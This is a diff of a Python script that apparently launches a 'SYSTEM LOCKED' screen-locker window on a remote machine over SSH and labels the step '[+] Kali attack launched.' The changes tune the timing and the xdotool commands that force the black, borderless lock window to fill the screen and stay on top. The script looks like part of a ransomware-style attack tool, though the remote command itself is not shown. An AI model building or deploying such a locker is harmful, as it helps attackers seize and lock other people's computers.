@@ -66,8 +66,10 @@ import subprocess
 import threading
 
 def force_fullscreen():
-    time.sleep(0.5)
+    # Wait 1 full second to ensure the window is fully drawn by X11
+    time.sleep(1.0)
     try:
+        # Only use xdotool if the window exists
         subprocess.run(["xdotool", "search", "--name", "SYSTEM LOCKED", "windowmove", "0", "0"], check=False)
         subprocess.run(["xdotool", "search", "--name", "SYSTEM LOCKED", "windowsize", "100%", "100%"], check=False)
         subprocess.run(["xdotool", "search", "--name", "SYSTEM LOCKED", "windowraise"], check=False)
@@ -118,6 +120,8 @@ root = tk.Tk()
 root.title("SYSTEM LOCKED")
 root.configure(background='black')
 root.overrideredirect(True)
+
+# FORCE FULLSCREEN GEOMETRY IMMEDIATELY
 screen_width = root.winfo_screenwidth()
 screen_height = root.winfo_screenheight()
 root.geometry(f"{screen_width}x{screen_height}+0+0")
@@ -176,7 +180,7 @@ root.mainloop()
         ssh.exec_command(exec_cmd)
         
         print("[*] Holding connection open to let GUI initialize...")
-        time.sleep(3)
+        time.sleep(3) 
         
         print("[+] Kali attack launched.")
         ssh.close()
